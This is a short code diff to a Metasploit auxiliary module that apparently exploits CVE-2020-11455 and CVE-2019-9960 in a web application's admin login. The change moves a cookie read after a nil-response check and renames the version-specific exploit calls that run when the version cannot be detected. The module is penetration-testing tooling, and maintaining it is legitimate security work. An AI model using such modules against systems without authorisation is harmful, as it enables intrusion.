@@ -134,8 +134,8 @@ class MetasploitModule < Msf::Auxiliary
       'method' => 'GET',
       'uri' => normalize_uri(uri, 'index.php', 'admin', 'authentication', 'sa', 'login')
     })
-    cookie = res.get_cookies
     fail_with(Failure::NoAccess, 'No response from server') unless res
+    cookie = res.get_cookies
 
     # this regex is version 4+ compliant, will fail on earlier versions which aren't vulnerable anyways.
     /"csrfTokenName":"(?<csrf_name>\w+)"/i =~ res.body
@@ -187,8 +187,9 @@ class MetasploitModule < Msf::Auxiliary
       # try them all!!!
       print_status('Unable to determine version, trying all exploits')
       cve_2020_11455 cookie, ip
-      cve_2019_9960_3_15_9 cookie, ip
-      cve_2019_9960_pre3_15_9 cookie, ip
+      cve_2019_9960_version_3 cookie, ip
+      cve_2019_9960_pre25 cookie, ip
+      return
     end
     vprint_status "Version Detected: #{version.version}"
     if version.between?(Rex::Version.new('4.0'), Rex::Version.new('4.1.11'))
